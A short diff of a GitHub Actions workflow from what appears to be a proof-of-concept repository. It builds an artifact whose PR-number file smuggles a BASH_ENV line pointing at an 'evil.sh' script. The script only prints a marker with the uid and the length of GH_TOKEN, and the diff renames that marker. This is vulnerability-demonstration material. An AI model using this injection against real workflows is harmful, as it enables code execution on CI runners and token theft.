@@ -14,7 +14,7 @@ jobs:
           printf '123\nBASH_ENV=/home/runner/work/result-poc/result-poc/evil.sh\n' > payload/pr-number.txt
           cat > payload/evil.sh <<'MARKER'
           #!/bin/bash
-          echo "POC-RESULT-MARKER uid=$(id -u) event=${GITHUB_EVENT_NAME} gh_token_len=${#GH_TOKEN}" >&2
+          echo "POC-RCE-MARKER uid=$(id -u) event=${GITHUB_EVENT_NAME} gh_token_len=${#GH_TOKEN}" >&2
           MARKER
       - uses: actions/upload-artifact@v4
         with:
